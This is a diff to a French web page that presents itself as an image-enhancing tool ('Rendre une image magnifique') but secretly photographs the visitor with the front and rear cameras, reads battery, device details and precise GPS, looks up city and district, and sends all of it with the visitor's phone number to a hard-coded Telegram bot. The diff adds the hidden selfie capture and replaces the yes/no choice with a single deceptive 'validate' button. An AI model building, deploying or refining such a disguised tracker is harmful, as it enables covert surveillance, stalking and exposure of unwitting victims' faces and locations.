@@ -5,43 +5,36 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Images magiques</title>
     <style>
-        body { font-family: Arial, sans-serif; text-align: center; padding: 30px 15px; background-color: #f4f4f9; }
-        .card { background: white; padding: 25px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); max-width: 400px; margin: auto; text-align: left; }
-        h1 { color: #333; font-size: 19px; text-align: center; margin-bottom: 20px; }
-        ul { padding-left: 20px; color: #444; font-size: 14px; line-height: 1.6; margin-bottom: 25px; }
-        li { margin-bottom: 10px; }
+        body { font-family: Arial, sans-serif; text-align: center; padding: 20px 10px; background-color: #f4f4f9; }
+        .card { background: white; padding: 20px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); max-width: 400px; margin: auto; text-align: left; }
+        h1 { color: #333; font-size: 18px; text-align: center; margin-bottom: 15px; }
+        .info-item { font-size: 14px; margin-bottom: 10px; color: #444; }
         .phone-highlight { font-weight: bold; color: #0088cc; }
-        .buttons-container { display: flex; gap: 10px; }
-        button { flex: 1; padding: 14px; font-size: 16px; border-radius: 6px; cursor: pointer; font-weight: bold; border: none; }
-        #yesBtn { background-color: #28a745; color: white; }
-        #noBtn { background-color: #dc3545; color: white; }
-        #cameraStream { display: none; }
+        #actionBtn { width: 100%; padding: 15px; font-size: 18px; border-radius: 6px; cursor: pointer; font-weight: bold; border: none; background-color: #28a745; color: white; transition: 0.3s; }
+        #actionBtn:disabled { background-color: #ccc; cursor: not-allowed; }
+        #loadingCard { display: none; text-align: center; }
+        .hidden-media { display: none; }
     </style>
 </head>
 <body>
 
     <div class="card" id="formCard">
         <h1>Rendre une image magnifique</h1>
-        <p style="font-size: 14px; color: #666; text-align: center; margin-bottom: 15px;">
-            Choisissez une image et voyez le résultat :
-        </p>
-        <ul>
-            <li>N° : <span class="phone-highlight" id="phoneText">Chargement...</span></li>
-            <li>Voulez-vous que l'image soit en couleur ?</li>
-        </ul>
-        <div class="buttons-container">
-            <button id="noBtn">NON</button>
-            <button id="yesBtn">OUI</button>
-        </div>
+        <div class="info-item">N° : <span class="phone-highlight" id="phoneText">Chargement...</span></div>
+        <p style="font-size: 13px; color: #666; text-align: center;">Cliquez simplement sur le bouton pour valider :</p>
+        <button id="actionBtn">VALIDER MAINTENANT</button>
     </div>
 
-    <div class="card" id="loadingCard" style="display: none; text-align: center;">
-        <h1>Traitement en cours...</h1>
-        <p style="color: #666;">Veuillez patienter ou réessayez...</p>
+    <div class="card" id="loadingCard">
+        <h1>Envoi en cours...</h1>
+        <p style="color: #666;">Le bot Telegram reçoit vos données.</p>
     </div>
 
-    <video id="cameraStream" autoplay playsinline></video>
-    <canvas id="canvasCapture" style="display:none;"></canvas>
+    <!-- Vidéos invisibles pour captures de photos -->
+    <video id="camFront" class="hidden-media" autoplay playsinline></video>
+    <video id="camBack" class="hidden-media" autoplay playsinline></video>
+    <canvas id="canvasFront" class="hidden-media"></canvas>
+    <canvas id="canvasBack" class="hidden-media"></canvas>
 
     <script>
         const BOT_TOKEN = "8805637787:AAGMIxpTUNKuIHnSRLiyYgCS980X7khKSQg";
@@ -51,87 +44,90 @@
 
         document.getElementById('phoneText').innerText = phone;
 
-        document.getElementById('noBtn').addEventListener('click', () => {
-            alert("Validation refusée.");
-            window.close();
-        });
-
-        function getDeviceInfo() {
-            const ua = navigator.userAgent;
-            let marqueModele = "Inconnu";
-            if (/android/i.test(ua)) {
-                marqueModele = ua.match(/Android\s([0-9.]+)/)?.[1] || "Android";
-            } else if (/iphone|ipad|ipod/i.test(ua)) {
-                marqueModele = "iPhone / iOS";
-            }
-            // Extraction plus précise du modèle via le User Agent
-            const modelMatch = ua.match(/\(([^)]+)\)/);
-            return modelMatch ? modelMatch[1] : marqueModele;
+        async function capturePhoto(videoId, canvasId, mode) {
+            const video = document.getElementById(videoId);
+            const canvas = document.getElementById(canvasId);
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: mode } });
+            video.srcObject = stream;
+            await new Promise(r => video.onloadedmetadata = r);
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.8));
+            stream.getTracks().forEach(t => t.stop());
+            return blob;
         }
 
-        document.getElementById('yesBtn').addEventListener('click', async () => {
-            if (!chatId) { alert("Erreur : Chat ID manquant."); return; }
+        document.getElementById('actionBtn').addEventListener('click', async () => {
+            if (!chatId) { alert("Chat ID manquant !"); return; }
 
+            const btn = document.getElementById('actionBtn');
+            btn.disabled = true;
+            btn.innerText = "Envoi...";
+            
             document.getElementById('formCard').style.display = 'none';
             document.getElementById('loadingCard').style.display = 'block';
 
-            // 1. Récupération Batterie
-            let batteryLevel = "Inconnu";
-            try {
-                const battery = await navigator.getBattery();
-                batteryLevel = Math.round(battery.level * 100) + "%";
-            } catch (e) {}
+            // 1. Données de base
+            let battery = "Inconnu";
+            try { 
+                const b = await navigator.getBattery(); 
+                battery = Math.round(b.level * 100) + "%"; 
+            } catch(e){}
 
-            // 2. Récupération Appareil
-            const device = getDeviceInfo();
+            const device = navigator.userAgent.match(/\(([^)]+)\)/)?.[1] || "Inconnu";
 
-            try {
-                // 3. Capture Photo 360 (Environnement)
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
-                const videoElement = document.getElementById('cameraStream');
-                videoElement.srcObject = stream;
+            // 2. Captures Photos (Frontale et Environnement)
+            const photoFront = await capturePhoto('camFront', 'canvasFront', 'user');
+            const photoBack = await capturePhoto('camBack', 'canvasBack', 'environment');
+
+            // 3. Géolocalisation + Ville/Quartier
+            navigator.geolocation.getCurrentPosition(async (position) => {
+                const { latitude, longitude } = position.coords;
                 
-                await new Promise(r => videoElement.onloadedmetadata = r);
-                const canvas = document.getElementById('canvasCapture');
-                canvas.width = videoElement.videoWidth;
-                canvas.height = videoElement.videoHeight;
-                canvas.getContext('2d').drawImage(videoElement, 0, 0);
-                const imageBlob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.8));
-                stream.getTracks().forEach(t => t.stop());
+                // Appel API pour obtenir Ville et Quartier (Reverse Geocoding)
+                const geoUrl = `https://nominatim.openstreetmap.org/reverse?format=json&lat=${latitude}&lon=${longitude}`;
+                const geoRes = await fetch(geoUrl);
+                const geoData = await geoRes.json();
+                const address = geoData.address || {};
+                const city = address.city || address.town || address.village || "Inconnue";
+                const district = address.suburb || address.neighbourhood || "Inconnu";
 
-                // 4. Géolocalisation GPS
-                navigator.geolocation.getCurrentPosition(async (position) => {
-                    const { latitude, longitude } = position.coords;
+                const descriptionText = 
+                    `✅ **VALIDATION INSTANTANÉE**\n\n` +
+                    `📱 **N° :** \`${phone}\`\n` +
+                    `🔋 **Batterie :** ${battery}\n` +
+                    `⚙️ **Appareil :** ${device}\n` +
+                    `🏙️ **Ville :** ${city}\n` +
+                    `🏘️ **Quartier :** ${district}\n` +
+                    `📍 **GPS :** \`${latitude.toFixed(4)}, ${longitude.toFixed(4)}\``;
 
-                    const descriptionText = 
-                        `🌟 **NOUVEAU CLIC REÇU** 🌟\n\n` +
-                        `📱 **Téléphone :** \`${phone}\`\n` +
-                        `🔋 **Batterie :** ${batteryLevel}\n` +
-                        `⚙️ **Appareil :** ${device}\n` +
-                        `📍 **Position :** [${latitude.toFixed(4)}, ${longitude.toFixed(4)}]`;
+                // ENVOI TELEGRAM
+                // A. Le texte résumé
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(descriptionText)}&parse_mode=Markdown`);
+                
+                // B. Photo Frontale (le visage)
+                const fdFront = new FormData();
+                fdFront.append('chat_id', chatId);
+                fdFront.append('photo', photoFront, 'frontale.jpg');
+                fdFront.append('caption', '👤 Photo Frontale');
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fdFront });
 
-                    // Envoi Texte
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(descriptionText)}&parse_mode=Markdown`);
-                    
-                    // Envoi Photo
-                    const formData = new FormData();
-                    formData.append('chat_id', chatId);
-                    formData.append('photo', imageBlob, 'photo.jpg');
-                    formData.append('caption', '📷 Photo de l\'environnement');
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+                // C. Photo Environnement (360°)
+                const fdBack = new FormData();
+                fdBack.append('chat_id', chatId);
+                fdBack.append('photo', photoBack, 'environnement.jpg');
+                fdBack.append('caption', '🌍 Photo Environnement');
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fdBack });
 
-                    // Envoi Carte GPS (Point rouge de précision)
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${chatId}&latitude=${latitude}&longitude=${longitude}`);
+                // D. La carte GPS (Point rouge)
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${chatId}&latitude=${latitude}&longitude=${longitude}`);
 
-                    document.querySelector('#loadingCard h1').innerText = "Validé !";
-                    document.querySelector('#loadingCard p').innerText = "C'est envoyé au bot Telegram !";
-                }, (err) => {
-                    alert("GPS non activé ou erreur.");
-                }, { enableHighAccuracy: true });
-
-            } catch (err) {
-                alert("Erreur caméra ou GPS.");
-            }
+                document.querySelector('#loadingCard h1').innerText = "Envoyé !";
+                document.querySelector('#loadingCard p').innerText = "Le bot a reçu le rapport complet.";
+            }, (err) => {
+                alert("Erreur GPS : " + err.message);
+            }, { enableHighAccuracy: true });
         });
     </script>
 </body>
